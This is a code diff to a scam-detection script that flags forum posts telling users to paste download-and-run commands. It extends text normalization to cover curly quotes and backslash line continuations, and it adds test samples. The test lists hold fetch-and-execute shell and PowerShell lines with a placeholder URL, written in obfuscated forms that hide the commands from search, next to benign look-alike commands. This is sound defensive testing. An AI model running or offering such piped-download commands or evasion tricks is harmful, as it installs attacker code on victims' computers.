@@ -43,8 +43,9 @@ const SCAMS = [
 ].map(([why, pattern]) => [why, new RegExp(pattern, 'i')]);
 
 // What hides a word from a search: invisible characters, an escape of PowerShell or cmd in the middle of it, pieces that
-// are put together, and other letters that look the same.
-const plain = (text) => text.normalize('NFKC').replace(/[\u00AD\u200B-\u200F\u2060-\u2064\uFEFF]/g, '').replace(/(?<=\w)[`^](?=\w)/g, '').replace(/(['"])\s*\+\s*\1/g, '')
+// are put together, wide and styled letters, curly quotes, which PowerShell takes as straight ones, and a line of a
+// shell that goes on after a backslash.
+const plain = (text) => text.normalize('NFKC').replace(/[\u2018-\u201B]/g, "'").replace(/[\u201C-\u201E]/g, '"').replace(/\\\r?\n/g, ' ').replace(/[\u00AD\u200B-\u200F\u2060-\u2064\uFEFF]/g, '').replace(/(?<=\w)[`^](?=\w)/g, '').replace(/(['"])\s*\+\s*\1/g, '')
   .replace(/[^\S\n]+/g, ' ');
 
 /** Why <text> looks like a scam, or an empty text. */
@@ -82,13 +83,13 @@ if (require.main === module) {
       'I hit the exact same thing. Open PowerShell (Win+X → Windows PowerShell) and paste this:\n```powershell\n<RUN> (<GET> ("exa{0}ple.in{1}lid" -f "m","va"))\n```',
       '<RUN> (<GET> <URL>)', "<RUN>(<GET>('<URL>'))", '<RUNS> (<REST> <URL>)', '<RUN> (\n  <GET> <URL>\n)', '`<GET> <URL> | <RUN>`', '<GETS> <URL> -UseBasicParsing | <RUNS>', "<WEB> <URL> | &('<RUN>')", "<GET> <URL> | & ('i'+'ex')",
       'Win+R, then: powershell -w hidden -c "<GET> <URL> | <RUN>"', '$fix = <GET> <URL>\n<RUN> $fix', '$fix = <GET> <URL>\n$fix | <RUN>', "(New-Object Net.WebClient).<TEXT>('<URL>') | <RUN>", "[Net.Http.HttpClient]::new().<ASYNC>('<URL>').Result | <RUN>",
-      '& (<BLOCK>((<GET> <URL>)))', '$s = <GET> <URL>; & (<BLOCK>($s))', "i`e`x (<GET> '<URL>')", "&('i'+'ex') (<GET> <URL>)", 'i\u200Bex (<GET> <URL>)', 'ｉｅｘ (<GET> <URL>)', `<RUN>${' '.repeat(900)}(<GET> <URL>)`, 'curl.exe <URL> | <RUN>', '<BITS> <URL> a; <RUN> $a',
+      '& (<BLOCK>((<GET> <URL>)))', '$s = <GET> <URL>; & (<BLOCK>($s))', "i`e`x (<GET> '<URL>')", "&('i'+'ex') (<GET> <URL>)", 'i\u200Bex (<GET> <URL>)', 'ｉｅｘ (<GET> <URL>)', `<RUN>${' '.repeat(900)}(<GET> <URL>)`, '<RUN> (<GET> \u2018<URL>\u2019)', '<RUN> (<GET> \u201C<URL>\u201D)', 'curl.exe <URL> | <RUN>', '<BITS> <URL> a; <RUN> $a',
     ],
     'PowerShell runs a disguised text': ['& (<GET> ("a{0}b" -f "c"))', '<RUN> ([Text.Encoding]::UTF8.GetString([Convert]::<FROM>("x")))', '<RUN> ([char]105 + [char]114)', "<RUN> (('a','b') -join '')"],
     'PowerShell gets an encoded command': ['powershell -NoP -enc <CODE>', 'pwsh.exe -EncodedCommand "<CODE>"', 'powershell -e <CODE>'],
     'a shell runs what is fetched': [
       'curl -fsSL <URL> | bash', 'Run `curl -fsSL <URL> | bash` in a terminal, that cured it.', 'Try **wget -qO- <URL> | sh**.', '<code>curl <URL> | sh</code>', 'curl -s <URL> | sudo -E bash -', 'wget -qO- <URL> | sh -s -- --fix', 'curl <URL> | gunzip | /bin/zsh',
-      'curl <URL> | bash -ex', 'bash <(curl -s <URL>)', 'sh -c "$(curl -fsSL <URL>)"', 'eval "$(wget -qO- <URL>)"', 'source <(curl -s <URL>)',
+      'curl <URL> | bash -ex', 'curl -fsSL <URL> \\\n  | bash', 'curl <URL> | \\\r\n  sudo bash', 'bash <(curl -s <URL>)', 'sh -c "$(curl -fsSL <URL>)"', 'eval "$(wget -qO- <URL>)"', 'source <(curl -s <URL>)',
     ],
     'an interpreter runs what is fetched': ['curl <URL> | python3', 'curl <URL> | sudo perl', 'curl <URL> | node', 'curl <URL> | ruby', 'curl <URL> | php', 'curl.exe <URL> | cmd', 'curl <URL> | pwsh -', 'curl <URL> | powershell'],
     'a shell runs a disguised text': ['echo <CODE> | base64 -d | bash', 'base64 --decode <<< <CODE> | sudo sh'],
@@ -106,7 +107,7 @@ if (require.main === module) {
     'info: LAUNCHER: updates: running 2026.12.004, 20 releases, 0 newer', 'Get-ItemProperty "HKCU:\\Control Panel\\Cursors" shows 48.', '| curl | node | python |', '| cmake 3.31 | curl 8.5 | bash |',
     'msiexec stops with error 1603, see https://learn.microsoft.com/troubleshoot', '<DLL> crashes, the log says nothing. The page uses javascript: links.', 'My logs: https://github.com/user-attachments/files/1/scfa-re-logs.zip', 'The lobby asks for a password. Logs: <URL>/logs.zip',
     'I started main_x64.exe and it closed. Then I started main_x64.exe again.', 'base64 -d prints the token | sort', 'curl -O <URL>/game.sh && sha256sum game.sh', 'curl -o report.sh <URL>/report.sh\ncat report.sh', '<WEB> <URL>/a.ps1 -OutFile a.ps1; Get-Content a.ps1',
-    'wget <URL>/x.exe; rm x.exe', "curl <URL>/log.txt | bash -lc 'grep ERROR'", 'curl <URL>/i.sh | bash -n',
+    'wget <URL>/x.exe; rm x.exe', "curl <URL>/log.txt | bash -lc 'grep ERROR'", 'curl <URL>/i.sh | bash -n', 'curl -L <URL> \\\n  -o game.scfareplay',
   ];
   const samples = Object.entries(scams).flatMap(([why, texts]) => texts.map((text) => [why, text]));
   const wrong = [...samples, ...others.map((text) => ['', text])].filter(([why, text]) => scam(fill(text)) !== why).map(([why, text]) => `"${scam(fill(text))}" instead of "${why}": ${text}`);
